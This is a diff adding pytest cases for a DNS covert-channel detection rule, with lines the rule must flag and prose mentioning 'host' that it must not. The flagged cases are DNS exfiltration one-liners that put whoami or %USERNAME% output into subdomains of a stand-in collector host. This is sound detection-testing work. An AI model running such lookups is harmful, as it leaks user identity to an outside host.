@@ -208,3 +208,35 @@ def test_dns_scan_stays_linear_on_long_lines(payload):
     RULE_COVERT_CHANNEL.offset_fn(payload)
     RULE_COVERT_CHANNEL.line_fn(payload)
     assert time.perf_counter() - start < 1
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "PING $(whoami).collector.example",
+        "NSLOOKUP %USERNAME%.collector.example",
+        "host\t$(whoami).collector.example",
+        "dig x.`whoami`",
+    ],
+)
+def test_windows_case_tabs_and_a_backtick_after_a_label_are_flagged(line):
+    assert RULE_COVERT_CHANNEL.match(line) != []
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        # The word host in prose, tables and code, found in public skills.
+        "The manifest declares the host (`AEFT` with a version range).",
+        "| `data-height` | the host's height | `420` |",
+        '| "Find execution on any host" | `Get_Event_Process` |',
+        '| `type` | Yes | Node type label (e.g. `"User"`, `"Host"`, `"IP"`) |',
+        "`--resolve` labels each host `private`, `public` or `not_found`.",
+        "HOST=$(az webapp show -n app --query defaultHostName -o tsv) || exit 1",
+        "The service host isn't `appservice`; do not change the host.",
+        "Grep for `.get('host')` and `.get('x-forwarded-host')`.",
+        "Host $(whoami).collector.example",
+    ],
+)
+def test_the_word_host_and_inline_code_after_it_are_not_a_lookup(text):
+    assert RULE_COVERT_CHANNEL.match(text) == []
